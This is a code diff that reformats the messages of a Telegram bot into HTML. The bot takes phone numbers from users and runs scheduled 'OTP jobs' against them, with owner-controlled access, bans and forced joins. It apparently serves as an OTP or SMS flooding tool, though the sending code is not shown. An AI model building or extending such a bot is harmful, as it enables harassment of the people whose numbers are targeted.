+            "<b>No Numbers</b>\n"
+            "<blockquote>❌ No numbers found.\n"
+            "Reply to a numbers message, or include them inline.</blockquote>",
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -899,7 +1104,7 @@ async def cmd_schedule(update: Update, context: ContextTypes.DEFAULT_TYPE):
         update.effective_user.id, phones, update.effective_chat.id, context.bot,
         until_ts=until_ts,
     )
-    await update.message.reply_text(reply)
+    await update.message.reply_text(reply, parse_mode=ParseMode.HTML)
 
 
 async def cmd_off(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -919,66 +1124,99 @@ async def cmd_off(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     if not phones:
         await update.message.reply_text(
-            "Reply to a numbers message with /off, or: /off +12025550192 ..."
+            "<b>Usage</b>\n"
+            "<blockquote>Reply to a numbers message with <code>/off</code>\n"
+            "or: <code>/off +12025550192 ...</code></blockquote>",
+            parse_mode=ParseMode.HTML,
         )
         return
 
     lines = [await stop_jobs(update.effective_user.id, p) for p in phones]
-    await update.message.reply_text("\n".join(lines))
+    await update.message.reply_text("\n\n".join(lines), parse_mode=ParseMode.HTML)
 
 
 async def cmd_unschedule(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not await gate(update, context):
         return
     reply = await stop_jobs(update.effective_user.id, phone=None)
-    await update.message.reply_text(reply)
+    await update.message.reply_text(reply, parse_mode=ParseMode.HTML)
 
 
 # ─── ADMIN COMMANDS ───────────────────────────────────────────────────────────
 async def cmd_admin(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_owner(update.effective_user.id):
         return
-    await update.message.reply_text(_admin_panel_text(), reply_markup=kb_admin_panel())
+    await update.message.reply_text(
+        build_admin_panel_message(),
+        reply_markup=kb_admin_panel(),
+        parse_mode=ParseMode.HTML,
+    )
 
 
 async def cmd_adduser(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_owner(update.effective_user.id):
         return
     if len(context.args) < 2:
-        await update.message.reply_text("Usage: /adduser <user_id> <days|forever>")
+        await update.message.reply_text(
+            "<b>Usage</b>\n<blockquote><code>/adduser &lt;user_id&gt; &lt;days|forever&gt;</code></blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
     try:
         uid = int(context.args[0])
     except ValueError:
-        await update.message.reply_text("user_id must be a number.")
+        await update.message.reply_text(
+            "<b>Invalid ID</b>\n<blockquote>❌ user_id must be a number.</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
     token = context.args[1].lower()
     if token == "forever":
         _mutate(lambda d: d["access"].__setitem__(str(uid), -1))
-        await update.message.reply_text(f"✅ User {uid} granted FOREVER access.")
+        await update.message.reply_text(
+            f"<b>Access Granted</b>\n<blockquote>✅ <b>User:</b> <code>{uid}</code>\n"
+            f"♾ <b>Duration:</b> Forever</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
     else:
         try:
             days = float(token)
         except ValueError:
-            await update.message.reply_text("days must be a number or 'forever'.")
+            await update.message.reply_text(
+                "<b>Invalid Duration</b>\n<blockquote>❌ Must be a number or 'forever'.</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
             return
         _mutate(lambda d: d["access"].__setitem__(str(uid), time.time() + days * 86400))
-        await update.message.reply_text(f"✅ User {uid} granted {days} day(s).")
+        await update.message.reply_text(
+            f"<b>Access Granted</b>\n<blockquote>✅ <b>User:</b> <code>{uid}</code>\n"
+            f"⏳ <b>Duration:</b> {days} day(s)</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
 
 
 async def cmd_removeuser(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_owner(update.effective_user.id):
         return
     if not context.args:
-        await update.message.reply_text("Usage: /removeuser <user_id>")
+        await update.message.reply_text(
+            "<b>Usage</b>\n<blockquote><code>/removeuser &lt;user_id&gt;</code></blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
     try:
         uid = int(context.args[0])
     except ValueError:
-        await update.message.reply_text("user_id must be a number.")
+        await update.message.reply_text(
+            "<b>Invalid ID</b>\n<blockquote>❌ user_id must be a number.</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
     _mutate(lambda d: d["access"].pop(str(uid), None))
-    await update.message.reply_text(f"✅ User {uid} removed (if present).")
+    await update.message.reply_text(
+        f"<b>Access Removed</b>\n<blockquote>✅ <b>User:</b> <code>{uid}</code></blockquote>",
+        parse_mode=ParseMode.HTML,
+    )
 
 
 async def cmd_ban(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -994,7 +1232,11 @@ async def cmd_ban(update: Update, context: ContextTypes.DEFAULT_TYPE):
         d["bans"] = list(bans)
     _mutate(_m)
     await stop_jobs(uid, phone=None)
-    await update.message.reply_text(f"🚫 User {uid} banned.")
+    await update.message.reply_text(
+        f"<b>User Banned</b>\n<blockquote>🚫 <b>User:</b> <code>{uid}</code>\n"
+        f"⛔ All their jobs stopped.</blockquote>",
+        parse_mode=ParseMode.HTML,
+    )
 
 
 async def cmd_unban(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1007,7 +1249,10 @@ async def cmd_unban(update: Update, context: ContextTypes.DEFAULT_TYPE):
     def _m(d):
         d["bans"] = [int(x) for x in d.get("bans", []) if int(x) != uid]
     _mutate(_m)
-    await update.message.reply_text(f"✅ User {uid} unbanned (if was banned).")
+    await update.message.reply_text(
+        f"<b>User Unbanned</b>\n<blockquote>✅ <b>User:</b> <code>{uid}</code></blockquote>",
+        parse_mode=ParseMode.HTML,
+    )
 
 
 async def cmd_open(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1015,7 +1260,10 @@ async def cmd_open(update: Update, context: ContextTypes.DEFAULT_TYPE):
         return
     _mutate(lambda d: d.__setitem__("open_mode", True))
     await update.message.reply_text(
-        "✅ Bot is OPEN.\nForce join required only if channel/group configured."
+        "<b>Bot Opened</b>\n"
+        "<blockquote>✅ Open mode is now active.\n"
+        "Force join applies only if a channel or group is configured.</blockquote>",
+        parse_mode=ParseMode.HTML,
     )
 
 
@@ -1023,7 +1271,11 @@ async def cmd_lock(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not is_owner(update.effective_user.id):
         return
     _mutate(lambda d: d.__setitem__("open_mode", False))
-    await update.message.reply_text("🔒 Bot is LOCKED. Only accessed users + owners can use it.")
+    await update.message.reply_text(
+        "<b>Bot Locked</b>\n"
+        "<blockquote>🔒 Only accessed users and owners can use the bot.</blockquote>",
+        parse_mode=ParseMode.HTML,
+    )
 
 
 async def cmd_broadcast(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -1034,7 +1286,10 @@ async def cmd_broadcast(update: Update, context: ContextTypes.DEFAULT_TYPE):
         text = message_text(update.message.reply_to_message).strip()
     if not text:
         await update.message.reply_text(
-            "Usage:\n/broadcast <message>\nor reply to a message with /broadcast"
+            "<b>Usage</b>\n"
+            "<blockquote><code>/broadcast &lt;message&gt;</code>\n"
+            "or reply to a message with <code>/broadcast</code></blockquote>",
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1052,7 +1307,10 @@ async def cmd_broadcast(update: Update, context: ContextTypes.DEFAULT_TYPE):
             await asyncio.sleep(0.05)
         except Exception:
             failed += 1
-    await update.message.reply_text(f"📣 Broadcast done. Sent: {sent} | Failed: {failed}")
+    await update.message.reply_text(
+        f"<b>Broadcast Sent</b>\n<blockquote>✅ Sent: {sent}\n❌ Failed: {failed}</blockquote>",
+        parse_mode=ParseMode.HTML,
+    )
 
 
 # ─── CALLBACK HANDLER ─────────────────────────────────────────────────────────
@@ -1073,23 +1331,28 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
     pending_input.pop(uid, None)
 
     # ─── USER MENU ───
-    if data == "menu:main" or data == "menu:help":
-        await _safe_edit(q, HELP_TEXT, reply_markup=kb_main(uid))
+    if data in ("menu:main", "menu:help"):
+        await _safe_edit(
+            q,
+            build_help_message(uid),
+            reply_markup=kb_main(uid),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "menu:close":
         try:
             await q.message.delete()
         except Exception:
-            await _safe_edit(q, "✖️ Closed.", reply_markup=kb_main(uid))
+            await _safe_edit(q, "⚪ Closed.", reply_markup=kb_main(uid))
         return
 
     if data == "menu:status":
         await _safe_edit(
             q,
-            f"📊 My Status\n\nUser ID: <code>{uid}</code>\n{_status_tag(uid)}",
-            parse_mode="HTML",
-            reply_markup=kb_main(uid),
+            build_status_message(uid),
+            reply_markup=kb_back_main(uid),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1098,40 +1361,73 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if ok:
             await _safe_edit(
                 q,
-                "✅ Verified! You can use the bot now.\n\nSend a phone number or open the menu.",
+                "<b>Verified</b>\n"
+                "<blockquote>✅ You can now use the bot.\n"
+                "Send a phone number or open the menu.</blockquote>",
                 reply_markup=kb_main(uid),
+                parse_mode=ParseMode.HTML,
             )
         else:
-            await _safe_edit(q, msg, reply_markup=markup)
+            await _safe_edit(q, msg, reply_markup=markup, parse_mode=ParseMode.HTML)
         return
 
     # ─── ADMIN PANEL ───
     if data == "admin:panel":
-        await _safe_edit(q, _admin_panel_text(), reply_markup=kb_admin_panel())
+        await _safe_edit(
+            q,
+            build_admin_panel_message(),
+            reply_markup=kb_admin_panel(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "admin:users":
-        await _safe_edit(q, "👥 Users", reply_markup=kb_users())
+        await _safe_edit(
+            q,
+            "<b>Users</b>\n<blockquote>Manage user access here.</blockquote>",
+            reply_markup=kb_users(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "admin:bans":
-        await _safe_edit(q, "🚫 Bans", reply_markup=kb_bans())
+        await _safe_edit(
+            q,
+            "<b>Bans</b>\n<blockquote>Ban or unban users.</blockquote>",
+            reply_markup=kb_bans(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "admin:open_toggle":
         _mutate(lambda d: d.__setitem__("open_mode", not bool(d.get("open_mode", False))))
-        await _safe_edit(q, _admin_panel_text(), reply_markup=kb_admin_panel())
+        await _safe_edit(
+            q,
+            build_admin_panel_message(),
+            reply_markup=kb_admin_panel(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "admin:force":
-        await _safe_edit(q, "📢 Force Join Settings", reply_markup=kb_force())
+        await _safe_edit(
+            q,
+            build_force_join_message(),
+            reply_markup=kb_force(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "admin:force_toggle":
         _mutate(lambda d: d.__setitem__(
             "force_join_enabled", not bool(d.get("force_join_enabled", False))
         ))
-        await _safe_edit(q, "📢 Force Join Settings", reply_markup=kb_force())
+        await _safe_edit(
+            q,
+            build_force_join_message(),
+            reply_markup=kb_force(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "admin:force_clear":
@@ -1139,16 +1435,26 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
             d["force_channel"] = ""
             d["force_group"] = ""
         _mutate(_m)
-        await _safe_edit(q, "🧹 Cleared channel + group.", reply_markup=kb_force())
+        await _safe_edit(
+            q,
+            "<b>Force Join Cleared</b>\n<blockquote>🧹 Channel and group removed.</blockquote>",
+            reply_markup=kb_force(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if data == "admin:setchannel":
         pending_input[uid] = "setchannel"
         await _safe_edit(
             q,
-            "📢 Send the channel username, link, or numeric ID.\n"
-            "Example: @mychannel  |  https://t.me/mychannel  |  -1001234567890",
+            "<b>Set Channel</b>\n"
+            "<blockquote>Send the channel username, link, or numeric ID.\n\n"
+            "Examples:\n"
+            "<code>@mychannel</code>\n"
+            "<code>https://t.me/mychannel</code>\n"
+            "<code>-1001234567890</code></blockquote>",
             reply_markup=kb_cancel("admin:force"),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1156,9 +1462,14 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         pending_input[uid] = "setgroup"
         await _safe_edit(
             q,
-            "👥 Send the group username, link, or numeric ID.\n"
-            "Example: @mygroup  |  https://t.me/mygroup  |  -1009876543210",
+            "<b>Set Group</b>\n"
+            "<blockquote>Send the group username, link, or numeric ID.\n\n"
+            "Examples:\n"
+            "<code>@mygroup</code>\n"
+            "<code>https://t.me/mygroup</code>\n"
+            "<code>-1009876543210</code></blockquote>",
             reply_markup=kb_cancel("admin:force"),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1166,11 +1477,12 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         pending_input[uid] = "adduser"
         await _safe_edit(
             q,
-            "➕ Send: <code>user_id days</code>\n"
+            "<b>Add User</b>\n"
+            "<blockquote>Send: <code>user_id days</code>\n"
             "Example: <code>8109124417 30</code>\n"
-            "Or for forever: <code>8109124417 forever</code>",
-            parse_mode="HTML",
+            "Forever: <code>8109124417 forever</code></blockquote>",
             reply_markup=kb_cancel("admin:users"),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1178,8 +1490,9 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         pending_input[uid] = "removeuser"
         await _safe_edit(
             q,
-            "➖ Send the user ID to remove access:",
+            "<b>Remove User</b>\n<blockquote>Send the user ID to remove access from.</blockquote>",
             reply_markup=kb_cancel("admin:users"),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1187,8 +1500,9 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         pending_input[uid] = "ban"
         await _safe_edit(
             q,
-            "🚫 Send the user ID to ban:",
+            "<b>Ban User</b>\n<blockquote>Send the user ID to ban.</blockquote>",
             reply_markup=kb_cancel("admin:bans"),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1196,8 +1510,9 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         pending_input[uid] = "unban"
         await _safe_edit(
             q,
-            "✅ Send the user ID to unban:",
+            "<b>Unban User</b>\n<blockquote>Send the user ID to unban.</blockquote>",
             reply_markup=kb_cancel("admin:bans"),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1205,56 +1520,46 @@ async def cb_router(update: Update, context: ContextTypes.DEFAULT_TYPE):
         access = _access_cache
         now = time.time()
         if not access:
-            text = "📋 No users have access."
+            text = "<b>Accessed Users</b>\n<blockquote>📋 No users have access.</blockquote>"
         else:
             lines = []
             for k, v in access.items():
                 if v == -1:
-                    lines.append(f"• {k} — ♾ forever")
+                    lines.append(f"• <code>{k}</code> — ♾ forever")
                 else:
                     left = max(0.0, (float(v) - now) / 86400)
                     if left > 0:
-                        lines.append(f"• {k} — {left:.1f}d")
-            text = "📋 Accessed Users:\n" + ("\n".join(lines) if lines else "(none active)")
-        await _safe_edit(q, text[:4000], reply_markup=kb_users())
+                        lines.append(f"• <code>{k}</code> — {left:.1f}d")
+            body = "\n".join(lines) if lines else "(none active)"
+            text = f"<b>Accessed Users</b>\n<blockquote>📋 {body}</blockquote>"
+        await _safe_edit(q, text[:4000], reply_markup=kb_users(), parse_mode=ParseMode.HTML)
         return
 
     if data == "admin:list_bans":
         bans = sorted(_bans_cache)
-        text = "🚫 Banned Users:\n" + ("\n".join(f"• {b}" for b in bans) if bans else "(none)")
-        await _safe_edit(q, text[:4000], reply_markup=kb_bans())
+        body = "\n".join(f"• <code>{b}</code>" for b in bans) if bans else "(none)"
+        text = f"<b>Banned Users</b>\n<blockquote>🚫 {body}</blockquote>"
+        await _safe_edit(q, text[:4000], reply_markup=kb_bans(), parse_mode=ParseMode.HTML)
         return
 
     if data == "admin:stats":
-        now = time.time()
-        active = sum(1 for v in _access_cache.values() if v == -1 or (v != -1 and float(v) > now))
-        forever = sum(1 for v in _access_cache.values() if v == -1)
-        known = len(_known_cache)
-        banned = len(_bans_cache)
-        running = sum(len(v) for v in active_jobs.values())
-        enabled, ch, grp = force_join_config()
-        text = (
-            f"📊 Bot Stats\n\n"
-            f"👑 Owners: {len(OWNER_IDS)}\n"
-            f"👥 Known users: {known}\n"
-            f"✅ Active access: {active} (♾ {forever} forever)\n"
-            f"🚫 Banned: {banned}\n"
-            f"⚙️ Running OTP jobs: {running}\n\n"
-            f"🌐 Open mode: {'🟢 ON' if is_open_mode() else '🔴 OFF'}\n"
-            f"📢 Force join: {'🟢 ON' if enabled else '🔴 OFF'}\n"
-            f"  • Channel: {ch or '(none)'}\n"
-            f"  • Group: {grp or '(none)'}"
+        await _safe_edit(
+            q,
+            build_stats_message(),
+            reply_markup=kb_admin_panel(),
+            parse_mode=ParseMode.HTML,
         )
-        await _safe_edit(q, text, reply_markup=kb_admin_panel())
         return
 
     if data == "admin:broadcast":
         pending_input[uid] = "broadcast"
         await _safe_edit(
             q,
-            "📣 Send the message text to broadcast to all known users + accessed users.\n"
-            "(Reply to a message with /broadcast works too.)",
+            "<b>Broadcast</b>\n"
+            "<blockquote>Send the message text to broadcast to all users.\n"
+            "Or reply to a message with <code>/broadcast</code>.</blockquote>",
             reply_markup=kb_cancel("admin:panel"),
+            parse_mode=ParseMode.HTML,
         )
         return
 
@@ -1266,7 +1571,7 @@ async def on_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
     if not text:
         return
 
-    # 1) custom reply-keyboard navigation (private only)
+    # 1) reply-keyboard navigation (private only)
     if update.effective_chat.type == "private":
         reply_action = REPLY_ACTIONS.get(text)
         if reply_action:
@@ -1292,7 +1597,7 @@ async def on_text(update: Update, context: ContextTypes.DEFAULT_TYPE):
     reply = await start_jobs_multi(
         uid, phones, update.effective_chat.id, context.bot
     )
-    await update.message.reply_text(reply)
+    await update.message.reply_text(reply, parse_mode=ParseMode.HTML)
 
 
 async def _handle_pending(update: Update, context: ContextTypes.DEFAULT_TYPE,
@@ -1300,42 +1605,66 @@ async def _handle_pending(update: Update, context: ContextTypes.DEFAULT_TYPE,
     if action == "adduser":
         parts = text.split()
         if len(parts) < 2:
-            await update.message.reply_text("Format: user_id days | user_id forever")
+            await update.message.reply_text(
+                "<b>Invalid Format</b>\n<blockquote>Use: <code>user_id days</code> or <code>user_id forever</code></blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
             return
         try:
             target = int(parts[0])
         except ValueError:
-            await update.message.reply_text("user_id must be a number.")
+            await update.message.reply_text(
+                "<b>Invalid ID</b>\n<blockquote>❌ user_id must be a number.</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
             return
         tok = parts[1].lower()
         if tok == "forever":
             _mutate(lambda d: d["access"].__setitem__(str(target), -1))
-            await update.message.reply_text(f"✅ {target} → FOREVER access.")
+            await update.message.reply_text(
+                f"<b>Access Granted</b>\n<blockquote>✅ <code>{target}</code> — ♾ forever</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
         else:
             try:
                 days = float(tok)
             except ValueError:
-                await update.message.reply_text("days must be a number or 'forever'.")
+                await update.message.reply_text(
+                    "<b>Invalid Duration</b>\n<blockquote>❌ Must be a number or 'forever'.</blockquote>",
+                    parse_mode=ParseMode.HTML,
+                )
                 return
             _mutate(lambda d: d["access"].__setitem__(str(target), time.time() + days * 86400))
-            await update.message.reply_text(f"✅ {target} → {days} day(s).")
+            await update.message.reply_text(
+                f"<b>Access Granted</b>\n<blockquote>✅ <code>{target}</code> — ⏳ {days} day(s)</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
         return
 
     if action == "removeuser":
         try:
             target = int(text.strip())
         except ValueError:
-            await update.message.reply_text("user_id must be a number.")
+            await update.message.reply_text(
+                "<b>Invalid ID</b>\n<blockquote>❌ user_id must be a number.</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
             return
         _mutate(lambda d: d["access"].pop(str(target), None))
-        await update.message.reply_text(f"✅ Removed {target} (if present).")
+        await update.message.reply_text(
+            f"<b>Access Removed</b>\n<blockquote>✅ <code>{target}</code></blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if action == "ban":
         try:
             target = int(text.strip())
         except ValueError:
-            await update.message.reply_text("user_id must be a number.")
+            await update.message.reply_text(
+                "<b>Invalid ID</b>\n<blockquote>❌ user_id must be a number.</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
             return
         def _m(d):
             bans = set(int(x) for x in d.get("bans", []))
@@ -1343,29 +1672,45 @@ async def _handle_pending(update: Update, context: ContextTypes.DEFAULT_TYPE,
             d["bans"] = list(bans)
         _mutate(_m)
         await stop_jobs(target, phone=None)
-        await update.message.reply_text(f"🚫 Banned {target} + stopped their jobs.")
+        await update.message.reply_text(
+            f"<b>User Banned</b>\n<blockquote>🚫 <code>{target}</code>\n"
+            f"⛔ All their jobs stopped.</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if action == "unban":
         try:
             target = int(text.strip())
         except ValueError:
-            await update.message.reply_text("user_id must be a number.")
+            await update.message.reply_text(
+                "<b>Invalid ID</b>\n<blockquote>❌ user_id must be a number.</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
             return
         def _m(d):
             d["bans"] = [int(x) for x in d.get("bans", []) if int(x) != target]
         _mutate(_m)
-        await update.message.reply_text(f"✅ Unbanned {target} (if was banned).")
+        await update.message.reply_text(
+            f"<b>User Unbanned</b>\n<blockquote>✅ <code>{target}</code></blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if action == "setchannel":
         _mutate(lambda d: d.__setitem__("force_channel", text.strip()))
-        await update.message.reply_text(f"📢 Channel set to: {text.strip()}")
+        await update.message.reply_text(
+            f"<b>Channel Set</b>\n<blockquote>📢 {text.strip()}</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if action == "setgroup":
         _mutate(lambda d: d.__setitem__("force_group", text.strip()))
-        await update.message.reply_text(f"👥 Group set to: {text.strip()}")
+        await update.message.reply_text(
+            f"<b>Group Set</b>\n<blockquote>👥 {text.strip()}</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if action == "broadcast":
@@ -1382,7 +1727,10 @@ async def _handle_pending(update: Update, context: ContextTypes.DEFAULT_TYPE,
                 await asyncio.sleep(0.05)
             except Exception:
                 failed += 1
-        await update.message.reply_text(f"📣 Broadcast done. Sent: {sent} | Failed: {failed}")
+        await update.message.reply_text(
+            f"<b>Broadcast Sent</b>\n<blockquote>✅ Sent: {sent}\n❌ Failed: {failed}</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
 
